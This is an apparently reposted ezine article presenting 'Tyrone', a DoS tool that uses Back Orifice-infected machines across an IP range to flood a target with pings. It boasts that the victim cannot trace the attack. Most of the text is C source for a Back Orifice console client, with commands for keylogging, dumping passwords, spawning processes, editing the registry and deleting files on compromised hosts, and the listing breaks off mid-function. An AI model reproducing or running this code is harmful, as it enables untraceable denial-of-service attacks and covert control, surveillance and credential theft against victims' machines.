@@ -1,0 +1,2034 @@
+In_our_honest_opinion — Tyrone v1.0Completely untraceable DoS tool for linux using Back Orifice. (In our honest opinion #1)eZine lover (@eZine)Published in In our honest opinion · 2 years agotyrone.sh by 
+
+Tyrone v1.0
+
+Completely untraceable DoS tool for linux using Back Orifice. (In our honest opinion #1)
+
+eZine lover (@eZine)
+Published in 
+In our honest opinion
+ · 2 years ago
+
+tyrone.sh by ben-z; 11/22/00 - neat DoS tool using B.O. servers for educational purposes only.. CAUSE YOU BETTER CALL TYRONE!
+
+thanks to #og @ irc.ndrsnet.com. benz@slacknet.org (ben-z@ndrsnet)
+
+Requires:
+
+bounix-1.21 (follow instructions in INSTALL file)
+
+Description:
+Sweeps an entire IP block with the Back Orifice command to spawn ping -t -l 5000 <target> . Depending on how many BO infected boxen are in the given range, it shouldn't take very long for a dozen or so computers to be sending large icmp_echo requests to your target. Of course the victim has no way of tracing back who actually launched the attack.
+
+Sorry i didn't have time to do this in C. Feel free to steal my idea if you want to code it better (with spoofing!)
+
+Usage:
+
+ ./tyrone <target> <ip block (i.e. 127.0)> [sleep after <n> packets (50)]
+
+* Note: A 28.8 modem does not lag at all using "50" for the sleep value. If your connection is any faster, you probably want to use a much higher value, i.e. 255.
+
+bounix.c
+
+/* boclient.c - Console client for Back Orifice */ 
+
+#include "config.h" 
+#include "bounix.h" 
+
+/* GLOBALS */ 
+
+unsigned long g_packet; 
+static long holdrand = 1L; 
+char g_password[ARGSIZE]; 
+char g_lastdata[BUFFSIZE]; 
+unsigned long g_lastpongip; 
+int g_lastpongport; 
+unsigned long host; 
+int udpsock; 
+char cwd[MAX_PATH]; 
+int port = PORT; 
+
+/*                    CRYPTING FUNCTIONS 
+ *                    (ISS x-force has xor teknique 
+ */ 
+
+void  msrand (unsigned int seed ) 
+{ 
+  holdrand = (long)seed; 
+} 
+
+int mrand ( void) 
+{ 
+  return(((holdrand = holdrand * 214013L + 2531011L) >> 16) & 0x7fff); 
+} 
+
+ 
+unsigned int getkey() 
+{ 
+  int x, y; 
+  unsigned int z; 
+
+  y = strlen(g_password); 
+  if (!y) 
+    return 31337; 
+  else { 
+    z = 0; 
+    for (x = 0; x < y; x++) 
+      z+= g_password[x]; 
+
+    for (x = 0; x < y; x++) 
+      { 
+	if (x%2) 
+	  z-= g_password[x] * (y-x+1); 
+	else 
+	  z+= g_password[x] * (y-x+1); 
+	z = z%RAND_MAX; 
+      } 
+    z = (z * y)%RAND_MAX; 
+    return z; 
+  } 
+} 
+
+void BOcrypt(unsigned char *buff, int len) 
+{ 
+  int y; 
+
+  if (!len) 
+    return; 
+
+  msrand(getkey()); 
+  for (y = 0; y < len; y++) 
+    buff[y] = buff[y] ^ (mrand()%256); 
+} 
+
+/* 
+ *                       I/O socket functions 
+ */ 
+
+int getpong(int sock)           /* loops through with select, returns 0 on correct ping response */ 
+{                               /* and 1 on a timeout or select error. */ 
+  struct sockaddr_in host; 
+  char buff[BUFFSIZE]; 
+  int hostsize, x, sel; 
+  unsigned long *pdw; 
+  unsigned char *ptr; 
+  unsigned long packetsize; 
+  unsigned char type; 
+  fd_set fds; 
+  struct timeval tv; 
+
+  FD_ZERO(&fds); 
+  FD_SET(sock, &fds); 
+  tv.tv_sec = 0; 
+  tv.tv_usec = 0; 
+  hostsize = sizeof(host); 
+
+  while ( (sel = select(sock+1, &fds, NULL, NULL, &tv)) > 0) 
+    { 
+      tv.tv_sec=0; 
+      tv.tv_usec=0; 
+
+      if ( (x = recvfrom(sock, buff, BUFFSIZE, 0, (struct sockaddr *)&host, &hostsize)) <= 0 ) { 
+	return(1); 
+      } 
+
+      BOcrypt(buff, x); 
+
+      if ( strncmp(buff, MAGICSTRING, MAGICSTRINGLEN) != 0) 
+	{ 
+	  printf("------- Garbage packet recieved from %s port %d -------\n", 
+		 inet_ntoa(host.sin_addr), 
+		 (int)ntohs(host.sin_port) ); 
+	  continue; 
+	} 
+      pdw = (unsigned long *)buff; 
+      pdw+=2; 
+      packetsize = __EL_LONG(*pdw); 
+      pdw+=2; 
+      ptr = (unsigned char *)pdw; 
+      type = *ptr++; 
+
+      if (!(type & PARTIAL_PACKET) && !(type & CONTINUED_PACKET ) && 
+	  (type == TYPE_PING)) 
+	{ 
+	  printf("------- Pong received from %s port %d -------\n", 
+		 inet_ntoa(host.sin_addr), 
+		 (int)ntohs(host.sin_port) ); 
+	  puts(ptr); 
+	  puts("------- End of data -------"); 
+	  g_lastpongip = host.sin_addr.s_addr; 
+	  g_lastpongport = (int)ntohs(host.sin_port); 
+	  return(0); 
+	} else { 
+	  printf("------- Non pong response from %s port %d -------\n", 
+		 inet_ntoa(host.sin_addr), 
+	     (int)ntohs(host.sin_port) ); 
+	  puts(ptr); 
+	  puts("------- End of data -------"); 
+	  continue; 
+	} 
+    } 
+  if (sel < 0) 
+    perror("select"); 
+
+  return(1); 
+} 
+
+ 
+int getinput(int sock) 
+{ 
+  struct sockaddr_in host; 
+  char buff[BUFFSIZE]; 
+  int hostsize, x, sel; 
+  unsigned long *pdw; 
+  unsigned char *ptr; 
+  unsigned long packetsize; 
+  unsigned long oldestpack, lastpacket, packetid, p; 
+  unsigned char type; 
+  struct timeval tv; 
+  fd_set fds; 
+
+  FD_ZERO(&fds); 
+  FD_SET(sock, &fds); 
+  tv.tv_sec = 10; 
+  tv.tv_usec = 0; 
+  hostsize = sizeof(host); 
+
+  while( (sel = select(sock+1, &fds, NULL, NULL, &tv)) > 0 ) 
+    { 
+      tv.tv_sec = 10;        /* check, does select modify tv? */ 
+      tv.tv_usec = 0; 
+
+      if ( (x = recvfrom(sock, buff, BUFFSIZE, 0, (struct sockaddr *)&host, 
+			 &hostsize)) <= 0) 
+	continue;           /* this still shouldnt happen */ 
+
+      BOcrypt(buff, x); 
+      if ( strncmp(buff, MAGICSTRING, MAGICSTRINGLEN) != 0) 
+	continue;                   /* this packet isnt for us, pass off */ 
+
+      pdw = (unsigned long *)buff;    /* parse out the packet */ 
+      pdw+=2; 
+      packetsize = *pdw++; 
+      packetsize = __EL_LONG(packetsize); 
+      packetid = *pdw++; 
+      packetid = __EL_LONG(packetid); 
+      ptr = (unsigned char *)pdw; 
+      type = *ptr++; 
+
+      /* this is a singular packet */ 
+      if (!(type & PARTIAL_PACKET) && !(type & CONTINUED_PACKET ) ) 
+	{ 
+	  printf("------- Packet received from %s port %d -------\n", 
+		 inet_ntoa(host.sin_addr), 
+		 (int)ntohs(host.sin_port) ); 
+	  puts(ptr); 
+	  puts("------- End of data -------"); 
+	  return 0;                                         /* success */ 
+	} 
+
+      /* first packet in a set of packets */ 
+      if (!(type & CONTINUED_PACKET)) 
+	{ 
+	  oldestpack = packetid; 
+	  printf("------- Packet received from %s port %d -------\n", 
+		 inet_ntoa(host.sin_addr), 
+		 (int)ntohs(host.sin_port) ); 
+	} 
+
+       if(type & CONTINUED_PACKET)             /* if we're here, i believe this will always be true */ 
+	 { 
+	                                       /* if packetid = lastpacket+1 (normal), this doesnt run */ 
+
+	   /* This code is B00l Shit. It's borken big time. 
+	   for(p=lastpacket; packetid > lastpacket+1; p++) 
+	     printf("Packet #%d in this collection is MIA\n", (int)(p-oldestpack)); 
+	   */ 
+	   lastpacket = packetid; 
+	 } 
+
+       puts(ptr); 
+
+       /* last packet in a set of packets */ 
+       if (!(type & PARTIAL_PACKET)) 
+	 { 
+	   puts("------- End of data -------"); 
+	   return 0;                                         /* success */ 
+	 } 
+    } 
+
+                                                             /* determine why we broke out of the loop */ 
+  if (sel == 0) 
+    puts("Timeout on wait, host may not be reachable, or no server installed\n"); 
+  else if (sel < 0) 
+    perror("select"); 
+
+  return(1);                                                 /* error */ 
+} 
+
+ 
+int sendping(unsigned long dest, int port, int sock) 
+{ 
+  unsigned char *ptr; 
+  unsigned long *pdw; 
+  unsigned long size; 
+  struct sockaddr_in host; 
+  char buff[BUFFSIZE]; 
+  int i; 
+  fd_set fdset; 
+  struct timeval tv; 
+
+  size = MAGICSTRINGLEN + (sizeof(unsigned long)*2) + 2; 
+  strcpy(buff, MAGICSTRING); 
+  pdw = (unsigned long *)(buff + MAGICSTRINGLEN); 
+  *pdw++ = __EL_LONG(size); 
+  *pdw++ = __EL_LONG((unsigned long)-1); 
+  ptr = (unsigned char *)pdw; 
+  *ptr++ = TYPE_PING; 
+  *ptr = 0; 
+
+  BOcrypt(buff, (int)size); 
+
+  host.sin_family = AF_INET; 
+  host.sin_port = htons((u_short)port); 
+  host.sin_addr.s_addr = dest; 
+
+  FD_ZERO(&fdset); 
+  FD_SET(sock, &fdset); 
+  tv.tv_sec = 10; 
+  tv.tv_usec = 0; 
+
+  i = select(sock+1, NULL, &fdset, NULL, &tv); 
+  if (i == 0) 
+    { 
+      printf(" Timeout waiting to send to socket\n"); 
+      return(1); 
+    } else if (i < 0) { 
+      perror("select: "); 
+      return(1); 
+    } 
+
+  if ( (sendto(sock, buff, size, 0, (struct sockaddr *)&host, sizeof(host))) != size ) 
+    { 
+      perror("sendto: "); 
+      return(1); 
+    } 
+
+  return 0; 
+} 
+
+ 
+int sendpacket(unsigned char type, const char *str1, const char *str2, unsigned long dest, int port, int sock) 
+{ 
+  unsigned char *ptr; 
+  unsigned long *pdw; 
+  unsigned long size; 
+  struct sockaddr_in host; 
+  char buff[BUFFSIZE]; 
+
+  if (dest == 0) 
+    { 
+      puts("Set a target host with the 'host' command.  (Type 'help' for assistance)"); 
+      return 1; 
+    } 
+  /*               4    4   1    ?        ?      1 
+   * ----------------------------------------------- 
+   * |MAGICSTRING|size|pakt|t|arg1... |arg2... |crc| 
+   * |           |    |num | |        |        |   | 
+   * ----------------------------------------------- 
+   */ 
+  size = MAGICSTRINGLEN + (sizeof(long)*2) + 3 + strlen(str1) + strlen(str2); 
+  strcpy(buff, MAGICSTRING); 
+  pdw = (unsigned long *)(buff + MAGICSTRINGLEN); 
+  *pdw++ = __EL_LONG(size); 
+  *pdw++ = __EL_LONG(g_packet); 
+  g_packet++; 
+  ptr = (unsigned char *)pdw; 
+  *ptr++ = type; 
+  strcpy(ptr, str1); 
+  ptr += strlen(str1) + 1; 
+  strcpy(ptr, str2); 
+
+  BOcrypt(buff, (int)size); 
+
+  host.sin_family = AF_INET; 
+  host.sin_port = htons((u_short)port); 
+  host.sin_addr.s_addr = dest; 
+
+  if ( (sendto(sock, buff, size, 0, (struct sockaddr *)&host, sizeof(host))) != size) 
+     { 
+       perror("sendto: "); 
+       return(1); 
+     } 
+  return 0; 
+} 
+
+ 
+/************************** MISC FUNCTIONS **************************/ 
+
+void fixfilename(char *buff, const char *cwd, const char *path) 
+{ 
+  if (path[0] == '\\') 
+    { 
+      strncpy(buff, cwd, 2); 
+      strncpy(buff+3, path, strlen(path)+1); 
+    } else if (strncmp(path+1, ":\\", 2) == 0){ 
+      strcpy(buff, path); 
+    } else { 
+      sprintf(buff, "%s%s", cwd, path); 
+    } 
+} 
+
+char *quotedstring(char *dest, char *src) 
+{ 
+  char *d, *s, c; 
+  int quote, escape; 
+
+  d=dest; 
+  s=src; 
+  quote=0; 
+  escape=0; 
+  do { 
+    c=*s++; 
+    if(quote==0) { 
+      if(c==' ') { 
+	*d++='\0'; 
+	break; 
+      } 
+      else if(c=='"') quote=1; 
+      else *d++=c; 
+    } 
+    else { 
+      if(escape==0) { 
+	if(c=='"') quote=0; 
+	else if(c=='\\') escape=1; 
+	else *d++=c; 
+      } 
+      else { 
+	*d++=c; 
+	escape=0; 
+      } 
+    } 
+  } while(c!='\0'); 
+
+  return s; 
+} 
+
+/**************************** MAIN ***************************/ 
+
+int main(int argc, char **argv) 
+{ 
+  struct sockaddr_in sockaddr; 
+  struct in_addr hostin; 
+  char *c, *d; 
+  char buff[1024]; 
+  char command[COMMANDSIZE]; 
+  char arg1[ARGSIZE]; 
+  char arg2[ARGSIZE]; 
+  int x; 
+  int clientport = 0; 
+  struct linger linger; 
+  int bufsize; 
+
+  printf("Back Orifice console client version %s\n", VERSIONSTR); 
+  printf(" (Type 'help' for assistance)\n"); 
+
+  host = 0; 
+  g_packet = 0; 
+  g_password[0] = 0; 
+  strcpy(cwd, "c:\\"); 
+
+  if (argc > 1) 
+    { 
+      for (x = 1; x < argc; x++) 
+	{ 
+	  if (argv[x][0] == '-' || argv[x][0] == '/') 
+	    { 
+	      switch (toupper(argv[x][1])) 
+		{ 
+		case 'H': 
+		case '?': 
+		  puts("boclient.exe [-p port]"); 
+		  return 0; 
+		case 'P': 
+		  if (argv[x][2] == 0) 
+		    { 
+		      x++; 
+		      clientport = atoi(argv[x]); 
+		    } else { 
+ 		      clientport = atoi(&argv[x][2]); 
+		    } 
+		  break; 
+		case 0: 
+		  puts("\"-\"?"); 
+		  break; 
+		default: 
+		  printf("Unknown commandline option: '%c'\n", argv[x][1]); 
+		  break; 
+		} 
+	    } 
+	} 
+    } 
+
+  if ( (udpsock = socket(PF_INET, SOCK_DGRAM, 0)) < 0) 
+    { 
+      perror("socket: "); 
+      return(1); 
+    } 
+
+  memset(&sockaddr, 0, sizeof(sockaddr)); 
+  sockaddr.sin_family = AF_INET; 
+  sockaddr.sin_port = htons((u_short)clientport); 
+
+  if ( (bind(udpsock, (struct sockaddr *)&sockaddr, sizeof(sockaddr))) < 0) 
+    { 
+      perror("bind: "); 
+      return(1); 
+    } 
+
+  linger.l_onoff = 0;          /* dont linger */ 
+  setsockopt(udpsock, SOL_SOCKET, SO_LINGER, (void *)&linger, sizeof(linger) ); 
+
+  while (!feof(stdin)) 
+    { 
+      if ( host == 0) 
+	printf("BO>"); 
+      else 
+	{ 
+	  hostin.s_addr = host; 
+	  printf("BO:%s>", inet_ntoa(hostin)); 
+	} 
+      arg1[0] = arg2[0] = 0; 
+      memset(buff, 0, BUFFSIZE); 
+      fgets(buff, 1024, stdin); 
+      if (buff[strlen(buff)-1] == '\n') 
+	buff[strlen(buff)-1] = '\0';              /* get rid of newline if there */ 
+
+      c = quotedstring(command,buff); 
+
+      while ( isspace((int)c[0]) )             /* advance to next nonspace character */ 
+	c++; 
+
+      c = quotedstring(arg1,c); 
+
+      while ( isspace((int)c[0]) )             /* advance to next nonspace character */ 
+	c++; 
+
+      c = quotedstring(arg2,c); 
+
+      if (executecommand(command, arg1, arg2))      /* parsing sucks, but we're done. lets go! */ 
+	printf("Command Failed\n"); 
+    } 
+  return 0; 
+}
+
+bounix.h
+
+#include <sys/types.h> 
+#include <sys/socket.h> 
+#include <netinet/in.h> 
+#include <arpa/inet.h> 
+#include <errno.h> 
+#include <stdlib.h> 
+#include <stdio.h> 
+#ifdef HAVE_UNISTD_H 
+#include <unistd.h> 
+#endif 
+#ifdef HAVE_SYS_TIME_H 
+#include <sys/time.h> 
+#endif 
+#ifdef HAVE_SYS_SELECT_H 
+#include<sys/select.h> 
+#endif 
+#ifdef HAVE_STRINGS_H 
+#include<strings.h> 
+#endif 
+#ifdef HAVE_MALLOC_H 
+#include <malloc.h> 
+#endif 
+#include <netdb.h> 
+#include <string.h> 
+#include <ctype.h> 
+#include "wcommon.h" 
+
+#define COMMANDSIZE 512 
+#define ARGSIZE 256 
+#define SWEEPDELAY 4 
+
+/* FUNCTIONS */ 
+void msrand (unsigned int seed ); 
+int mrand (void); 
+unsigned int getkey(); 
+void BOcrypt(unsigned char *buff, int len); 
+
+int pingsweepsubnet(char *arg1, int udpsock, int port); 
+int sendping(unsigned long dest, int port, int sock); 
+int sendpacket(unsigned char type, const char *str1, const char *str2, 
+	       unsigned long dest, int port, int sock); 
+
+int getpong(int sock); 
+int getinput(int sock); 
+
+void fixfilename(char *buff, const char *cwd, const char *path); 
+int executecommand(char *command, char *arg1, char *arg2); 
+
+void printhelp(void); 
+void givehelpcommand(char *arg1); 
+
+/* STRUCTURES */ 
+
+struct packlink { 
+  int size; 
+  unsigned long id; 
+  void *data; 
+  unsigned long host; 
+  struct packlink *prev; 
+  struct packlink *next; 
+};
+
+commands.c
+
+#include "config.h" 
+#include "bounix.h" 
+extern int udpsock; 
+extern int port; 
+extern unsigned long host; 
+extern char cwd[MAX_PATH]; 
+extern char g_password[ARGSIZE]; 
+
+void printhelp(void) 
+{ 
+printf("\ 
+Back Orifice Client v%s help:  (Type help command for more help)\n\ 
+ BO commands:\n \ 
+  host  ping  pinglist  status  passwd  quit  sweep  sweeplist\n\ 
+ File commands: \n\ 
+  dir  del  copy  ren  find  freeze  melt  view  tcpsend  tcprecv\n\ 
+ Directory commands: \n\ 
+  cd  rd  md\n\ 
+ System commands: \n\ 
+  info  passes  dialog  keylog  reboot  httpon  httpoff  lockup\n\ 
+ Network commands: \n\ 
+  netview  netconnect  netdisconnect  netlist  resolve  sharelist  shareadd  sharedel\n\ 
+ Plugin commands: \n\ 
+  pluginexec pluginkill pluginlist\n\ 
+ Process commands: \n\ 
+  proclist  prockill  procspawn\n\ 
+ Registry commands: \n\ 
+  regmakekey  regdelkey  regdelval  reglistkeys  reglistvals  regsetval\n\ 
+ Multimedia commands:  \n\ 
+  listcaps  capframe  capavi  capscreen  sound  \n\ 
+ Redir commands:\n\ 
+  redirlist rediradd  redirdel\n\ 
+ Console application commands: \n\ 
+  applist  appadd  appdel\n\ 
+", VERSIONSTR); 
+} 
+
+int executecommand(char *command, char *arg1, char *arg2) 
+{ 
+  unsigned long dest; 
+  int x; 
+  char buff[BUFFSIZE]; 
+  char buff2[BUFFSIZE]; 
+  char str[46];  /* you figure it out */ 
+  struct in_addr hostin; 
+  struct hostent *hptr; 
+  unsigned char *ptr; 
+  FILE *file; 
+
+  if (strcasecmp(command, "HELP" ) == 0 || strcmp(command, "?") == 0 ) 
+    { 
+      if (!strlen(arg1) ) 
+	printhelp(); 
+      else 
+	givehelpcommand(arg1); 
+    } 
+  else if (strcasecmp(command, "QUIT") == 0) 
+    { 
+      close(udpsock); 
+      exit(0); 
+    } 
+  else if (strcasecmp(command, "HOST") == 0 ) 
+    { 
+      /* Is it a hostname or a valid address? */ 
+      if((host=inet_addr(arg1))==(unsigned long)-1) { 
+	/* Ain't an address, assuming hostname */ 
+	if((hptr=gethostbyname(arg1))==NULL) { 
+	  host = 0; 
+	  hostin.s_addr = host; 
+	  printf("resolver said: eat me.\n"); 
+	  return(1); 
+	} 
+	printf("official hostname: %s  address: %s\n", 
+	       hptr->h_name, 
+	       inet_ntoa(*(struct in_addr *)hptr->h_addr_list[0])); 
+	if ( (host = *(unsigned long *)hptr->h_addr_list[0]) == (unsigned long)-1) { 
+	  host = 0; 
+	  hostin.s_addr = host; 
+	  printf("resolver returned bogus IP address!\n"); 
+	  return(1); 
+	} 
+      } 
+
+      if ((x = atoi(arg2))) port = x; 
+
+      hostin.s_addr = host; 
+      printf("New host: %s:%d\n", inet_ntoa(hostin), port ); 
+
+    } 
+  else if (strcasecmp(command, "PING") == 0) 
+    { 
+      if (!sendpacket(TYPE_PING, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "STATUS") == 0) 
+    { 
+      hostin.s_addr = host; 
+      printf("Current Back Orifice Console Client status:\n Host: %s port %d\n", 
+	     inet_ntoa(hostin), port ); 
+      printf(" Remote dir: %s\n", cwd); 
+    } 
+  else if (strcasecmp(command, "DIR") == 0) 
+    { 
+      if (arg1[0] == 0) 
+	sprintf(buff, "%s*", cwd); 
+      else { 
+	if (arg1[0] == '\\') 
+	  { 
+	    strncpy(buff, cwd, 3); 
+	    strcpy(buff+3, arg1); 
+	  } else if (strncmp(arg1+1, ":\\", 2) == 0 ){ 
+	    strcpy(buff, arg1); 
+	  } else { 
+	    strcpy(buff, cwd); 
+	    strcat(buff, arg1); 
+	  } 
+	x = strlen(buff); 
+	if (buff[x-1] == '\\'); 
+	strcat(buff, "*"); 
+      } 
+      if (!sendpacket(TYPE_DIRECTORYLIST, buff,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "CD") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply directory name"); 
+	return(1); 
+      } 
+      strcpy(cwd, arg1); 
+      x = strlen(cwd); 
+      if (cwd[x-1] != '\\'); 
+      strcat(cwd, "\\"); 
+      printf("New directory on host is %s\n", cwd); 
+    } 
+  else if (strcasecmp(command, "DEL") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply filename"); 
+	return(1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      if (!sendpacket(TYPE_FILEDELETE, buff,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "COPY") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply filename"); 
+	return (1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      if (arg2[0] == 0) 
+	{ 
+	  ptr = strrchr(buff, '\\'); 
+	  ptr++; 
+	  sprintf(buff2, "%s%s", cwd, ptr); 
+	} else { 
+	  fixfilename(buff2, cwd, arg2); 
+	} 
+      if (!sendpacket(TYPE_FILECOPY, buff,buff2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "FIND") == 0) 
+    { 
+      if ( (arg1[0] == 0) || (arg2[0] == 0) ) { 
+	puts("Must supply file & pathname"); 
+	return (1); 
+      } 
+      if (!sendpacket(TYPE_FILEFIND, arg1,arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "FREEZE") == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) 
+	{ 
+	  puts("Must supply source and destination filenames"); 
+	  return(1); 
+	} 
+      fixfilename(buff, cwd, arg1); 
+      fixfilename(buff2, cwd, arg2); 
+      if (!sendpacket(TYPE_FILEFREEZE, buff,buff2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "MELT") == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) { 
+	puts("Must supply source and destination filenames"); 
+	return(1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      fixfilename(buff2, cwd, arg2); 
+      if (!sendpacket(TYPE_FILEMELT, buff,buff2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "VIEW") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply filename"); 
+	return(1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      if (!sendpacket(TYPE_FILEVIEW, buff,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "MD") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply directory name"); 
+	return(1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      if (!sendpacket(TYPE_DIRECTORYMAKE, buff, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "RD") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply directory name"); 
+	return(1); 
+      } 
+      fixfilename(buff, cwd, arg1); 
+      if (!sendpacket(TYPE_DIRECTORYDELETE, buff, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "INFO")  == 0) 
+    { 
+      if (!sendpacket(TYPE_SYSINFO, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PASSES")  == 0) 
+    { 
+      if (!sendpacket(TYPE_SYSLISTPASSWORDS, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "DIALOG")  == 0) 
+    { 
+      if ( (arg1[0] == 0) || (arg2[0] == 0)) { 
+	puts("Must supply dialog box text and title"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_SYSDIALOGBOX, arg1,arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "NETVIEW")  == 0) 
+    { 
+      if (!sendpacket(TYPE_NETVIEW, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "NETLIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_NETCONNECTIONS, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "NETCONNECT")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply resource name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_NETUSE, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "NETDISCONNECT") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply resource name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_NETDELETE, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PROCLIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_PROCESSLIST, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PROCKILL")  == 0) 
+    { 
+      if (!sendpacket(TYPE_PROCESSKILL, arg1,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PROCSPAWN")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply at least application name"); 
+	return(1); 
+      } 
+      sprintf(buff, "%s %s", arg1, arg2); 
+      if (!sendpacket(TYPE_PROCESSSPAWN, buff,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PASSWD") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	g_password[0] = 0; 
+	printf("Password removed.\n"); 
+      } else { 
+	strcpy(g_password, arg1); 
+	printf("New encryption password set to '%s'\n", g_password); 
+      } 
+    } 
+  else if (strcasecmp(command, "REN") == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply filename"); 
+	return(1); 
+      } else { 
+	fixfilename(buff, cwd, arg1); 
+	if (arg2[0] == 0) 
+	  { 
+	    ptr = strrchr(buff, '\\'); 
+	    ptr++; 
+	    sprintf(buff2, "%s%s", cwd, ptr); 
+	  } else { 
+	    fixfilename(buff2, cwd, arg2); 
+	  } 
+	if (!sendpacket(TYPE_FILERENAME, buff,buff2, host, port, udpsock)) 
+	  return(getinput(udpsock)); 
+	else 
+	  return(1); 
+      } 
+    } 
+  else if (strcasecmp(command, "RESOLVE")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply hostname"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_RESOLVEHOST, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "SHARELIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_NETEXPORTLIST, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "SHAREADD")  == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) { 
+	puts("Must supply share name and path"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_NETEXPORTADD, arg1,arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "SHAREDEL")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply share name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_NETEXPORTDELETE, arg1,"", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "KEYLOG")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply log filename"); 
+	return(1); 
+      } 
+      if (strcasecmp(arg1, "STOP") == 0) 
+	{ 
+	  if (!sendpacket(TYPE_SYSENDKEYLOG, "","", host, port, udpsock)) 
+	    return(getinput(udpsock)); 
+	  else 
+	    return(1); 
+	} else { 
+	  if (!sendpacket(TYPE_SYSLOGKEYS, arg1,"", host, port, udpsock)) 
+	    return(getinput(udpsock)); 
+	  else 
+	    return(1); 
+	} 
+    } 
+  else if (strcasecmp(command, "REGMAKEKEY")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply key name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REGISTRYCREATEKEY, arg1, "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REGDELKEY")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply key name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REGISTRYDELETEKEY, arg1, "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REGDELVAL")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply value name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REGISTRYDELETEVALUE, arg1, "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REGLISTKEYS")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply key name"); 
+	return(1); 
+      } 
